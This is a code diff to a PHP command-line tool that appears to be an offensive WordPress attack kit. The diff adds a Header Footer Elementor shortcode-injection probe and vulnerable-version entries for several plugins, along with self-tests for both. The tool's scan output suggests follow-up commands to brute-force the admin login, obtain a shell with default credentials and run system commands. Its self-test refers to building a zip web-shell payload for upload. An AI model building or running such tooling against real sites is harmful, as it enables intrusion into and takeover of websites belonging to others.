@@ -61,12 +61,16 @@ function cmd_scan(Http $h, array $opts) {
         say(col('[x]', 'm'), $v['target'] . $cve . ' — ' . $v['title'], 'y');
     }
 
+    $hfe = hfe_probe($h, $plugins, $home);
+    record('hfe', $hfe);
+    print_hfe($hfe);
+
     head('NEXT STEP');
     dim('php bbhx.php -u ' . $h->base . ' shell -U admin -P admin123');
     dim('php bbhx.php -u ' . $h->base . ' brute -U admin');
     dim('php bbhx.php -u ' . $h->base . ' cmd --cmd "whoami"');
 
-    return ['wp' => $wp, 'plugins' => $plugins, 'themes' => $themes, 'users' => $users, 'uploads' => $uploads, 'misc' => $misc, 'vulns' => $hits];
+    return ['wp' => $wp, 'plugins' => $plugins, 'themes' => $themes, 'users' => $users, 'uploads' => $uploads, 'misc' => $misc, 'vulns' => $hits, 'hfe' => $hfe];
 }
 
 function cmd_vuln(Http $h, array $opts) {
@@ -105,6 +109,10 @@ function cmd_vuln(Http $h, array $opts) {
     $wfm = wfm_check($h, $plugins);
     record('wp_file_manager', $wfm);
     print_wfm($wfm);
+
+    $hfe = hfe_probe($h, $plugins, $home);
+    record('hfe', $hfe);
+    print_hfe($hfe);
 }
 
 function cmd_enum(Http $h, array $opts) {
@@ -349,6 +357,17 @@ function print_table_rows(array $cols, array $rows, array $clip = []) {
     };
     fwrite(STDOUT, col($line($cols), 'B') . PHP_EOL);
     foreach ($norm as $nr) fwrite(STDOUT, $line($nr) . PHP_EOL);
+}
+
+function cmd_hfe(Http $h, array $opts) {
+    $wp = detect_wordpress($h);
+    $home = $wp['home']['body'];
+    $plugins = enum_plugins($h, $home);
+    record('target', $h->base);
+    record('plugins', $plugins);
+    $hfe = hfe_probe($h, $plugins, $home);
+    record('hfe', $hfe);
+    print_hfe($hfe);
 }
 
 function cmd_panel(Http $h, array $opts) {
@@ -1250,6 +1269,45 @@ function cmd_selftest() {
     $okThZip ? ok('nasa-font tema: zip payload (1 entry shell v4, lint bersih) + nama entry/URL uploads/nasa-custom-fonts/<dir>/<shell> OK')
         : bad('nasa-font zip/url: ' . json_encode($thZip));
     @unlink($thZip['zip']);
+    // 6f3) HFE + 8 plugin advisory 2026-12: vuln_db, versi, probe helper
+    $hfeHits = array_column(vuln_hits(['header-footer-elementor' => ['version' => '2.9.6']], null), 'slug');
+    $hfeSafe = vuln_hits(['header-footer-elementor' => ['version' => '2.9.10']], null);
+    $advHits = array_column(vuln_hits([
+        'elementor' => ['version' => '4.4.4'],
+        'hostinger-reach' => ['version' => '1.8.4'],
+        'litespeed-cache' => ['version' => '7.9.4'],
+        'modern-cart' => ['version' => '1.1.3'],
+        'woocommerce' => ['version' => '10.7.1'],
+        'woocommerce-payments' => ['version' => '10.7.1'],
+        'wp-live-chat-support' => ['version' => '10.0.17'],
+    ], null), 'slug');
+    $advSafe = array_column(vuln_hits([
+        'elementor' => ['version' => '4.4.5'],
+        'hostinger-reach' => ['version' => '1.8.10'],
+        'litespeed-cache' => ['version' => '7.9.6'],
+        'modern-cart' => ['version' => '1.1.4'],
+        'woocommerce' => ['version' => '11.4.2'],
+        'woocommerce-payments' => ['version' => '10.7.3'],
+        'wp-live-chat-support' => ['version' => '10.0.18'],
+    ], null), 'slug');
+    $okAdvHfe = in_array('header-footer-elementor', $hfeHits, true) && empty($hfeSafe)
+        && count($advHits) === 7 && empty($advSafe)
+        && hfe_ver_vuln('2.9.6') === true && hfe_ver_vuln('2.9.9') === true && hfe_ver_vuln('2.9.10') === false
+        && hfe_ver_vuln('1.4.9') === false && hfe_ver_vuln(null) === null && hfe_ver_vuln('') === null;
+    $okAdvHfe ? ok('vuln plugin 2026-12: HFE 2.9.6 kena / 2.9.10 aman + 7 advisory lain (elementor 4.4.4, hostinger-reach 1.8.4, litespeed 7.9.4, modern-cart 1.1.3, woocommerce 10.7.1, woocommerce-payments 10.7.1, wp-live-chat-support 10.0.17) kena, versi patched aman')
+        : bad('vuln plugin 2026-12: ' . json_encode([$hfeHits, $hfeSafe, $advHits, $advSafe]));
+    $hfeHtml = '<header class="ehf-header"><form class="hfe-search-button-wrapper"><input class="hfe-search-form__input" type="search" name="s" value="[hfe_current_year]"></form><nav class="hfe-breadcrumbs"><span class="hfe-breadcrumbs-text">Search results for:[hfe_current_year]</span></nav></header>';
+    $hfeMk = hfe_markers($hfeHtml);
+    $hfeRaw = hfe_reflect_check($hfeHtml, '2026');
+    $hfeExec = hfe_reflect_check('<input class="hfe-search-form__input" value="2026"><span class="hfe-breadcrumbs-text">Search results for:2026</span>', '2026');
+    $hfeClean = hfe_reflect_check('<input class="hfe-search-form__input" value="&#x5B;hfe_current_year&#x5D;"><span class="hfe-breadcrumbs-text">Search results for:&#x5B;hfe_current_year&#x5D;</span>', '2026');
+    $hfeNoMk = hfe_markers('<html><body>hello</body></html>');
+    $okHfeProbe = $hfeMk['search'] && $hfeMk['breadcrumbs'] && $hfeMk['header']
+        && $hfeRaw['raw'] && !$hfeRaw['executed'] && has($hfeRaw['evidence'], 'hfe_current_year')
+        && $hfeExec['executed'] && !$hfeExec['raw'] && !$hfeClean['raw'] && !$hfeClean['executed']
+        && !$hfeNoMk['search'] && !$hfeNoMk['breadcrumbs'] && !$hfeNoMk['header'];
+    $okHfeProbe ? ok('hfe probe helper OK (marker search/breadcrumbs/header, raw_reflect vs executed vs neutralized &#x5B;..&#x5D;, evidence)')
+        : bad('hfe probe helper: ' . json_encode([$hfeMk, $hfeRaw, $hfeExec, $hfeClean]));
     // 6g) tema output (blood & neon): banner, col on/off, box/head
     $Gc = $G['color']; $Gj = $G['json'];
     $G['color'] = true; $G['json'] = false;
@@ -1299,6 +1357,14 @@ function cmd_selftest() {
         'wp-rocket'        => ['version' => '3.24.1'],
         'locateandfilter'  => ['version' => '1.7'],
         'ics-calendar'     => ['version' => '12.3.2'],
+        'elementor'        => ['version' => '4.4.4'],
+        'header-footer-elementor' => ['version' => '2.9.6'],
+        'hostinger-reach'  => ['version' => '1.8.4'],
+        'litespeed-cache'  => ['version' => '7.9.4'],
+        'modern-cart'      => ['version' => '1.1.3'],
+        'woocommerce'      => ['version' => '10.7.1'],
+        'woocommerce-payments' => ['version' => '10.7.1'],
+        'wp-live-chat-support' => ['version' => '10.0.17'],
     ], null);
     $notHit = array_diff($dbSlugs, array_column($hits, 'slug'));
     ($missing || $notHit) ? bad('vuln_db/probe: missing=' . implode(',', $missing) . ' nothit=' . implode(',', $notHit))
